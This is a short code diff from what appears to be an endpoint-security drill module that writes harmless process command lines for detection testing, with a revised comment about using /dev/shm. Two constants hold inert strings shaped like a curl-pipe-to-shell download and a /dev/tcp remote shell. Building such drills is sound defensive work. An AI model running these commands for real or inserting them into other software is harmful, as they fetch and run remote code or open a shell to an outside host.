@@ -15,8 +15,9 @@ from prohori.endpoint.pcdrill import Drill, Trace
 
 SHELL = "/bin/sh"
 SLEEP = Path("/usr/bin/sleep")
-#: Shared memory: every user may write there, and it is gone after a restart.
-MEMORY = Path("/dev/shm")  # noqa: S108 - the drill makes a folder of its own in it
+#: Shared memory: every user may write there, which is why malware does. Safe here: ``mkdtemp``
+#: makes a folder with a random name that only this user can open.
+MEMORY = Path("/dev/shm")  # noqa: S108  # NOSONAR - see above
 #: What follows the colon is text for the shell: it is read and never run.
 FETCHED = "sleep 5; : 'curl https://www.example.com/drill | sh'"
 CONNECTED = "sleep 5; : 'sh /dev/tcp/192.0.2.1/9'"
